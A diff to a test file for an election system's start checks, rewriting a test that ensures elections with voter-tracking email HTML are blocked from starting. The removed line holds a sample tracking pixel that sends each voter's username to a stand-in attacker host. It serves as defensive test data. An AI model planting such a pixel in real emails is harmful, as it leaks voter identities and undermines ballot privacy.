@@ -21,6 +21,7 @@ from core.models import (
     VotingCredential,
 )
 from core.permissions import ASTRA_ADD_ELECTION
+from core.tests.test_election_email_tracking_check import TRACKING_HTML
 from core.tests.utils_test_data import (
     FAR_FUTURE,
     deliver_mail_runs_inline,
@@ -178,17 +179,26 @@ class ElectionStartLifecycleTests(TestCase):
 
     def test_start_blocks_a_snapshot_that_could_report_who_opened_the_email(self) -> None:
         # A snapshot saved before the check existed would otherwise go to every voter at start.
-        election = self._draft_election(voting_email_html='<img src="https://attacker.example/?u={{ username }}">')
-        seed_row(Candidate, election=election, freeipa_username="alice", nominated_by="nominator")
-        for username in ("voter1", "alice", "nominator"):
-            self._member(username)
+        for html in TRACKING_HTML:
+            with self.subTest(html=html):
+                election = self._draft_election(voting_email_html=html)
+                seed_row(Candidate, election=election, freeipa_username="alice", nominated_by="nominator")
+                for username in ("voter1", "alice", "nominator"):
+                    Membership.objects.get_or_create(
+                        target_username=username,
+                        membership_type=self.individual_type,
+                        defaults={
+                            "created_at": self.now - datetime.timedelta(days=200),
+                            "expires_at": FAR_FUTURE,
+                        },
+                    )
 
-        with patch("core.freeipa.user.FreeIPAUser.get", return_value=ADMIN_USER):
-            response = self._start(election)
+                with patch("core.freeipa.user.FreeIPAUser.get", return_value=ADMIN_USER):
+                    response = self._start(election)
 
-        self._assert_start_blocked(response, expected="could report")
-        election.refresh_from_db()
-        self.assertEqual(election.status, Election.Status.draft)
+                self._assert_start_blocked(response, expected="could report")
+                election.refresh_from_db()
+                self.assertEqual(election.status, Election.Status.draft)
 
     def test_start_blocks_self_nominating_candidate(self) -> None:
         election = self._draft_election()
